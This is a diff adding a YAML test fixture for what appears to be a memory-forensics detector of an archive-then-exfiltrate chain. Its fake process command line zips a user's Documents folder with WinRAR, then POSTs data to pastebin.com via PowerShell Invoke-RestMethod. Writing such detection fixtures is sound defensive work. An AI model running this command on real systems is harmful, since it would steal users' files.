@@ -1,0 +1,8 @@
+description: archive then exfiltration chain on same entity
+artifacts:
+  process:
+    - {pid: 21000, ppid: 1234, name: cmd.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 210000, cmdline: "winrar.exe a C:\\Temp\\data.rar C:\\Users\\admin\\Documents\\* && powershell.exe -c Invoke-RestMethod -Uri https://pastebin.com -Method Post -Body $data", image_path: "C:\\Temp\\winrar.exe"}
+  connection:
+    - {owner_pid: 21000, protocol: "TCPv4", local_addr: "10.0.0.5", local_port: 49218, remote_addr: "104.22.16.12", remote_port: 443, state: "ESTABLISHED"}
+expect:
+  findings: [memory.collection_exfil_chain]
